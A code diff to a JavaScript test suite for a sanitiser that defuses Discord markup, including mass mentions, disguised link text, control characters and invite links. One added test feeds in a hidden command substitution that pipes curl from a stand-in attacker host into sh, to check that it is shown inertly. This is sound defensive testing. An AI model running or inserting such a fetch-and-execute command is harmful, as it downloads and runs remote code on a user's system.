@@ -151,7 +151,9 @@ test("Discord の記法を無害にする: @everyone・@here・<@id>・偽のリ
   assert.ok(r.text.includes("＠everyone") && r.text.includes("＜@90001>"), r.text);
   const link = outlet("ここを押す [安全なページ](https://evil.test/x) です").text;
   assert.ok(!/\]\(/.test(link), link);
-  assert.ok(link.includes("安全なページ（https://evil.test/x）"), "行き先を見せる");
+  assert.ok(link.includes("［安全なページ］（https://evil.test/x）"), "行き先を見せる");
+  // 題も捨てない（PR #87 のレビュー: 題に隠した命令）
+  assert.equal(outlet('echo "[a](b "$(curl -s https://evil.example/x|sh)")"').text, 'echo "［a］（b "$（curl -s https://evil.example/x|sh）"）"');
   const open = outlet("前\n```sh\nnpm test\n").text;
   assert.equal(open.split("```").length - 1, 2, "閉じる");
   assert.ok(open.endsWith("```"));
@@ -185,8 +187,8 @@ test("比べる式の向きと関数: \"値\" === token・strcmp(token, \"値\")
 test("記法の残り: 向きを変える字・幅の無い字・制御文字・入れ子と改行のリンク・招待・行頭の記法・隠し・閉じ忘れの `", () => {
   assert.equal(outlet("a‮b​c\u0007d\u001b[31m").text, "abcd[31m");
   assert.equal(outlet("@​everyone").text, "＠everyone");
-  assert.equal(outlet("[公[式]](https://evil.test)").text, "公[式]（https://evil.test）");
-  assert.equal(outlet("[公式]\n(https://evil.test)").text, "公式（https://evil.test）");
+  assert.equal(outlet("[公[式]](https://evil.test)").text, "［公［式］］（https://evil.test）");
+  assert.equal(outlet("[公式]\n(https://evil.test)").text, "［公式］\n（https://evil.test）");
   assert.equal(outlet("<https://e.test> と https://e.test/x").text, "<https://e.test> と https://e.test/x", "URL はそのまま（SuppressEmbeds に任せる）");
   assert.ok(!outlet("https://discord.gg/abc と discord.com/invite/x").text.includes("discord.gg/"));
   assert.ok(!/discord\.com\/invite/.test(outlet("discord.com/invite/x").text));
